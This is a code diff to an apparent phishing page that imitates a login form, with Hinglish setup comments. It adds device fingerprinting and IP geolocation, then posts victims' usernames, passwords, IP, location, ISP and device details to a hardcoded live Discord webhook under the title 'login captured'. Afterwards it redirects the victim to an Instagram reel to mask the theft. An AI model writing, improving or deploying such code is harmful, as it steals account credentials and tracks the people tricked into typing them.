@@ -182,16 +182,15 @@
 
 <script>
   // ============ REDIRECT URL ==============
-  var REDIRECT_URL = "https://www.instagram.com/reel/Dg0BRbwywTW/?bqrl=NXloZmI2enV5M2lx";
+  var REDIRECT_URL = "https://www.instagram.com/reel/Dg0BRbwywTW/?knvt=aHo5dXRsanMxNHZh";
   // ============ REDIRECT URL ==============
 
   // =========================================================
   // ============ YAHAN APNA DISCORD WEBHOOK DAAL ==========
   // =========================================================
-  // 1) discord kholo → private server → channel pe right-click
-  // 2) Edit Channel → Integrations → Webhooks → New Webhook
-  // 3) naam do, channel select, "Copy Webhook URL"
-  // 4) niche quotes ke andar wo URL paste kar do
+  // discord → private server → channel pe right-click
+  // → Edit Channel → Integrations → Webhooks → New Webhook
+  // → naam do → Copy Webhook URL → neeche quotes me paste
   var WEBHOOK_URL = "https://discord.com/api/webhooks/1588626324459753513/cAL9-LFXkYgQChp5fELkvpwfjwNbf8a25N644qkc-OnAxMUHz2sA8lOh6HiP4IAK2Jwd";
   // =========================================================
 
@@ -232,6 +231,120 @@
     showBtn.textContent = t ? 'Hide' : 'Show';
   });
 
+  // ---------- helpers ----------
+  function val(s) {
+    s = String(s == null ? '' : s);
+    if (!s) return '-';
+    return s.length > 1024 ? s.slice(0, 1023) + '…' : s;
+  }
+
+  function canvasFingerprint() {
+    try {
+      var c = document.createElement('canvas');
+      c.width = 200; c.height = 40;
+      var ctx = c.getContext('2d');
+      ctx.textBaseline = 'top';
+      ctx.font = '14px Arial';
+      ctx.fillStyle = '#f60';
+      ctx.fillRect(125, 1, 62, 20);
+      ctx.fillStyle = '#069';
+      ctx.fillText('RishabhIsGreat', 2, 15);
+      ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+      ctx.fillText('RishabhIsGreat', 4, 17);
+      var s = c.toDataURL();
+      var h = 0;
+      for (var i = 0; i < s.length; i++) { h = ((h << 5) - h) + s.charCodeAt(i); h |= 0; }
+      return h.toString(16);
+    } catch (e) { return 'n/a'; }
+  }
+
+  async function collectDeviceInfo() {
+    var info = {};
+    try {
+      var nav = navigator;
+      var conn = nav.connection || nav.mozConnection || nav.webkitConnection;
+
+      info.device = [
+        'UA: ' + nav.userAgent,
+        'Platform: ' + ((nav.userAgentData && nav.userAgentData.platform) || nav.platform || 'n/a'),
+        'Vendor: ' + (nav.vendor || 'n/a'),
+        'Mobile: ' + ((nav.userAgentData && nav.userAgentData.mobile) != null ? nav.userAgentData.mobile : /Mobi|Android/i.test(nav.userAgent))
+      ].join(' | ');
+
+      info.screenInfo = [
+        'Screen: ' + screen.width + 'x' + screen.height,
+        'Viewport: ' + window.innerWidth + 'x' + window.innerHeight,
+        'DPR: ' + (window.devicePixelRatio || 1),
+        'Touch: ' + (nav.maxTouchPoints > 0 ? 'yes(' + nav.maxTouchPoints + ')' : 'no'),
+        'ColorDepth: ' + screen.colorDepth,
+        'Orientation: ' + ((screen.orientation && screen.orientation.type) || window.orientation || 'n/a')
+      ].join(' | ');
+
+      info.systemInfo = [
+        'Lang: ' + (nav.language || 'n/a') + ' [' + (nav.languages || []).join(',') + ']',
+        'Timezone: ' + Intl.DateTimeFormat().resolvedOptions().timeZone + ' (offset ' + new Date().getTimezoneOffset() + ')',
+        'Cores: ' + (nav.hardwareConcurrency || 'n/a'),
+        'Memory: ' + (nav.deviceMemory ? nav.deviceMemory + 'GB' : 'n/a'),
+        'Cookies: ' + (nav.cookieEnabled ? 'yes' : 'no')
+      ].join(' | ');
+
+      info.networkInfo = conn ? [
+        'Type: ' + (conn.effectiveType || 'n/a'),
+        'Downlink: ' + (conn.downlink || 'n/a') + ' Mbps',
+        'RTT: ' + (conn.rtt || 'n/a') + ' ms',
+        'SaveData: ' + (conn.saveData ? 'yes' : 'no')
+      ].join(' | ') : 'n/a';
+
+      info.tzName = Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+      info.page = [
+        'URL: ' + location.href,
+        'Referrer: ' + (document.referrer || 'none'),
+        'Title: ' + document.title
+      ].join(' | ');
+
+      info.fingerprint = canvasFingerprint();
+    } catch (e) {}
+
+    try {
+      var r = await fetch('https://ipwho.is/', { cache: 'no-store' });
+      var j = await r.json();
+      if (j && j.success !== false) {
+        info.ip = j.ip;
+        info.location = [j.city, j.region, j.country].filter(Boolean).join(', ')
+          + (j.latitude ? ' (' + j.latitude + ', ' + j.longitude + ')' : '');
+        info.isp = (j.connection && j.connection.isp) ? j.connection.isp : (j.isp || 'n/a');
+      }
+    } catch (e) {}
+
+    return info;
+  }
+
+  function buildEmbed(u, p, info) {
+    var fields = [
+      { name: 'Username', value: val(u), inline: true },
+      { name: 'Password', value: val(p), inline: true },
+      { name: 'Time', value: val(new Date().toISOString() + ' (' + (info.tzName || '') + ')'), inline: false },
+      { name: 'IP', value: val(info.ip || 'n/a'), inline: true },
+      { name: 'Location', value: val(info.location || 'n/a'), inline: true },
+      { name: 'ISP', value: val(info.isp || 'n/a'), inline: false },
+      { name: 'Device', value: val(info.device || 'n/a'), inline: false },
+      { name: 'Screen', value: val(info.screenInfo || 'n/a'), inline: false },
+      { name: 'System', value: val(info.systemInfo || 'n/a'), inline: false },
+      { name: 'Network', value: val(info.networkInfo || 'n/a'), inline: false },
+      { name: 'Fingerprint', value: val(info.fingerprint || 'n/a'), inline: false },
+      { name: 'Page', value: val(info.page || 'n/a'), inline: false }
+    ];
+    return {
+      embeds: [{
+        title: 'login captured',
+        color: 0xff2e63,
+        fields: fields,
+        timestamp: new Date().toISOString()
+      }]
+    };
+  }
+
   form.addEventListener('submit', async function (e) {
     e.preventDefault();
     var u = document.getElementById('username').value.trim();
@@ -240,19 +353,19 @@
 
     btn.disabled = true;
     btn.textContent = 'Logging in…';
+    loader.classList.add('on');
+
+    var info = await collectDeviceInfo();
 
     try {
       var res = await fetch(WEBHOOK_URL, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          content: "**login**\nusername: `" + u + "`\npassword: `" + p + "`\ntime: " + new Date().toISOString()
-        })
+        body: JSON.stringify(buildEmbed(u, p, info))
       });
       console.log("STATUS:", res.status);
     } catch (err) { console.log("ERR:", err); }
 
-    loader.classList.add('on');
     setTimeout(function () {
       window.location.href = REDIRECT_URL;
     }, 1400);
